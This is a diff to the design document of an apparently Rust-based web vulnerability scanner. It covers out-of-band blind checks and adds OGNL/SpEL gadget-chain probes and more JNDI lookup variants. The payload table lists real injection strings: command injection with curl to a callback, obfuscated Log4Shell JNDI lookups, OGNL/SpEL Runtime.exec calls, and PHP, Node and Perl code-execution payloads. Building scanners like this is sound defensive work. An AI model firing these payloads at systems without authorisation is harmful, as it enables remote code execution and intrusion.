@@ -5,7 +5,9 @@ bugs (SSRF, blind XXE, blind command injection, Log4Shell-style JNDI, language
 code injection) never change the response body. The only reliable proof is a
 callback to a listener we control. Phase 3 adds that listener, the payload
 algebra around it, the first four blind checks, and late correlation into the
-report; Phase 4c extends the corpus to five runtime code-injection checks.
+report; Phase 4c extends the corpus to five runtime code-injection checks and
+Phase 4i adds OGNL/SpEL gadget-chain probes plus expanded JNDI lookup
+variants (see [`14-gadgets.md`](14-gadgets.md)).
 
 Data flow, one line:
 
@@ -86,7 +88,7 @@ still unreported is returned by `late_interactions()` after the active stage.
 
 ## 3. The checks (`vane-checks/src/blind_checks.rs`)
 
-All nine are `CheckScope::Request`: they iterate `ctx.insertion_points`, send
+All eleven are `CheckScope::Request`: they iterate `ctx.insertion_points`, send
 their probes, and wait once per request (not once per parameter).
 
 | Check | `id()` | typeIndex | Phase | Sink | Payload |
@@ -94,7 +96,9 @@ their probes, and wait once per request (not once per parameter).
 | SSRF | `ssrf.oast` | 3146256 | A2 | URL-ish params (`url`, `redirect_uri`, `callback`, values already starting `http://`…) | callback URL |
 | blind XXE | `xxe.oast` | 1049600 | A2 | whole XML body | DOCTYPE entity with `SYSTEM "<callback>"` referenced in the root element |
 | blind command injection | `cmdi.oast` | 1048832 | A3 | query/body/cookie/JSON/header points | `;curl <callback>;` and `\|curl <callback>\|` |
-| Log4Shell-style | `log4shell.jndi` | 3146240 | A3 | `User-Agent`/`Referer`/`X-Forwarded-For` + all params | `${jndi:ldap://<id>.<zone>/a}` and a `${lower:j}` obfuscation |
+| Log4Shell-style | `log4shell.jndi` | 3146240 | A3 | `User-Agent`/`Referer`/`X-Forwarded-For` + all params | 7 lookups: `ldap`, `ldaps`, `rmi`, `dns`, `${lower:j}`, `${lower:l}${lower:d}ap`, `${env:VANE:-j}ndi` |
+| OGNL gadget chain | `ognl.gadget` | 1052448 | A3 | all non-path/non-body points (incl. headers) | `%{@java.net.InetAddress@getByName('<domain>')}`, `@java.lang.Runtime@getRuntime().exec('curl <url>')` and a chained variant, `${@java.net.InetAddress@...}` |
+| SpEL gadget chain | `spel.gadget` | 1052448 | A3 | all non-path/non-body points (incl. headers) | `${T(java.net.InetAddress).getByName('<domain>')}`, `${T(java.lang.Runtime).getRuntime().exec('curl <url>')}`, `#{T(java.net.InetAddress)...}`, `[[${T(java.lang.Runtime)...}]]`, `${new java.net.URL('<url>')...}` |
 | PHP code injection | `codeinjection.php` | 1051648 | A3 | all non-path points | `<?php system('curl <callback>') ?>` and two function variants |
 | server-side JS injection | `codeinjection.node` | 1051904 | A3 | all non-path points | `require('child_process').exec('curl <callback>')` plus `process.mainModule` and constructor-chain variants |
 | Perl code injection | `codeinjection.perl` | 1052160 | A3 | all non-path points | `open(my $vane, '-\|', 'curl <callback>')`, `qx{...}`, `system(...)` |
@@ -156,6 +160,10 @@ fixture target and the scanner share one set of ports.
   preset with fixed loopback listener ports. Against it, `vane scan` reports
   all three HTTP/DNS-confirmed findings and the HTML/JSON reports show the
   callbacks.
+- `vane-audit/tests/e2e_gadgets.rs` + `examples/gadget-demo/`: live
+  OGNL/SpEL/JNDI fixtures trigger real DNS/HTTP callbacks for the A3 gadget
+  checks; medium-tier scans report all three families and a light-tier scan
+  sends none. See [`14-gadgets.md`](14-gadgets.md).
 
 The e2e suite caught a real routing bug: `parse_request_head` split the request
 line on every space, so a payload containing a space (`;curl http://…`) was
